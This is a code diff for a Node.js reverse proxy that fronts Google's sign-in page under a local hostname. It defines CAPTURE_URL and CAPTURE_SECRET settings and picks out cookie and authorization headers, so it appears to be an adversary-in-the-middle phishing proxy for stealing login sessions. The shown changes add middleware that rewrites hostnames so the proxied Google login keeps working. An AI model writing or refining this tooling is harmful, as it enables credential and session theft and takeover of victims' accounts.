@@ -6,6 +6,7 @@ import zlib from "node:zlib";
 import "dotenv/config";
 
 const UPSTREAM = process.env.UPSTREAM || "https://accounts.google.com";
+const upstreamHost = new URL(UPSTREAM).host;
 const CAPTURE_URL = process.env.CAPTURE_URL;
 const SECRET = process.env.CAPTURE_SECRET;
 const HOST = process.env.PROXY_HOSTNAME || "login.local";
@@ -78,6 +79,16 @@ app.use("/__gstatic", createProxyMiddleware({
   pathRewrite: { "^/__gstatic": "" },
 }));
 
+// Rewrite the proxy hostname in the request URL (e.g., continue/followup
+// query params) to the upstream host so upstream requests are valid.
+app.use((req, res, next) => {
+  const proxyHost = req.headers.host;
+  if (proxyHost && req.url && req.url.includes(proxyHost)) {
+    req.url = req.url.replaceAll(proxyHost, upstreamHost);
+  }
+  next();
+});
+
 const pick = (h = {}) => {
   const o = {};
   for (const k of ["cookie", "authorization", "referer", "origin", "user-agent", "x-same-domain"])
@@ -108,7 +119,6 @@ app.use(createProxyMiddleware({
     proxyReq: (proxyReq, req) => {
       proxyReq.setHeader("accept-encoding", "identity");
       
-      const upstreamHost = new URL(UPSTREAM).host;
       const proxyHost = req.headers.host;
 
       // Rewrite path parameters (like continue, followup) back to Google
